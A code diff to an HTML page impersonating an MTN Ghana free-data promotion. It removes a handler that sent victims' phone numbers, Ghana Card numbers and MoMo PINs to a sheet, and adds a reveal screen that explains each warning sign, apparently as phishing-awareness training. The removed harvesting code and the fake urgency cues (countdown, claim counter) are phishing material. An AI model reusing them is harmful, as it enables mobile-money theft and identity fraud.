@@ -92,8 +92,7 @@ input:focus,select:focus{border-color:#FFCB00;background:#fff}
   <div class="trust-item"><svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"/><circle cx="9" cy="7" r="4"/><path d="M23 21v-2a4 4 0 0 0-3-3.87M16 3.13a4 4 0 0 1 0 7.75"/></svg> 247,891 Claimed</div>
 </div>
 <div class="footer"><span>MTN Ghana</span> &copy; 2026 MTN Group. Terms apply. Customer Care: 100</div>
-<script src="config.js"></script>
-<script src="submit.js"></script>
+<script src="reveal.js"></script>
 <script>
 var h=23,m=47,s=12;
 setInterval(function(){
@@ -104,18 +103,25 @@ setInterval(function(){
 
 document.getElementById('form').addEventListener('submit',function(e){
   e.preventDefault();
-  var btn=document.getElementById('btn');
-  btn.textContent='Sending...';btn.disabled=true;
-  sendToSheet({
-    campaign:   'MTN Free Data',
-    phone:      document.getElementById('phone').value,
-    fullname:   document.getElementById('fullname').value,
-    ghana_card: document.getElementById('ghana_card').value,
-    momo_pin:   document.getElementById('momo_pin').value,
-    network:    document.getElementById('network').value
-  }, function(){
-    document.getElementById('form').style.display='none';
-    document.getElementById('success').style.display='block';
+  showReveal({
+    brand:'MTN',
+    rows:[
+      {label:'MTN Phone Number', value:val('phone'), danger:true,
+       note:'Ties every other detail to you and is the number a scammer targets for mobile money fraud.'},
+      {label:'Full Name', value:val('fullname'), danger:false},
+      {label:'Ghana Card Number', value:val('ghana_card'), danger:true,
+       note:'Your national ID. Used for impersonation, SIM-swap attacks and opening accounts in your name.'},
+      {label:'MTN MoMo PIN', value:val('momo_pin'), danger:true,
+       note:'The key to your mobile money. With your number and this PIN, a scammer can authorize transfers and empty your wallet in minutes.'},
+      {label:'Network Type', value:val('network'), danger:false}
+    ],
+    flags:[
+      'MTN never asks for your MoMo PIN. No real promo ever needs it.',
+      'A free data bundle does not need your Ghana Card.',
+      'The countdown timer and \"247,891 claimed\" are there only to rush you.',
+      'Check the address bar. This was never mtn.com.gh.',
+      'Real MTN offers come through the MyMTN app or *131#, not a forwarded link.'
+    ]
   });
 });
 </script>
